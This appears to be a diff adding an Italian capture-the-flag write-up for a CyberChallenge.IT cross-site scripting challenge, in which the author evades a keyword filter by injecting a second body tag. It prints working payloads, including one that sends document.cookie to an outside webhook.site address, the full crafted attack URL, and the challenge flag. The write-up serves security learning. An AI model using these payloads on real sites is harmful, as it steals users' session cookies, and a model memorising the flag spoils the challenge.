@@ -1,0 +1,24 @@
+Vedo che il sito è vulnerabile a XSS mettendo nella sezione della richiesta un tag <script></script> allora mando una richiesta per vedere se riesco a sfruttare la vulnerabilità: <script>alert(2)</script>
+
+Ma vedo che non funziona, quindi provo comunque ad usare la vecchia vulnerabilità e provo a farmi una fetch:
+<script>fetch("https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/")</script>
+
+Ma ugualmente non funziona, vedo che la stessa perola "script" è bannata.
+Vedo che il mio input viene inserito dentro un tag <body><body> e quindi mi è possibile leggerlo su scehermo dopo l'inserimento.
+
+Scopro che usando come payload "<body onload=alert(2)>" il body precedente "scompare", lasciando il mio e quindi l'attacco funziona.
+La sintassi HTML è molto stretta sul fatto che deve esserci un singolo body per pagina, quindi quando incontra il secondo semplicemente vengono presi gli attributi del body interno e vengono applicati a quello esterno e in questo modo sfrutto questa propritetà.
+
+(Ho poi scoperto che anche la parola "img" è bannata, sennò avrei potuto usare una "onerror" con una risorsa inesistente <img src=x onerror=alert(1)>)
+
+Comunque a questo punto posso usare come payload:
+
+<body onload=fetch('https://webhook.site/86fb9b24-0a21-43f7-a5af-2a054e6cb9fb/'+document.cookie)>
+
+Che mi forgia la richiesta:
+
+http://xss4.challs.cyberchallenge.it/?html=%3Cbody+onload%3Dfetch%28%27https%3A%2F%2Fwebhook.site%2F86fb9b24-0a21-43f7-a5af-2a054e6cb9fb%2F%27%2Bdocument.cookie%29%3E
+
+Che mandata al report (quindi cliccata dall'admin) mi da la flag che decodo con cyberchef:
+
+CCIT%7B8e498129556696f9a5c9ab1707464624%7D --> CCIT{8e498129556696f9a5c9ab1707464624}
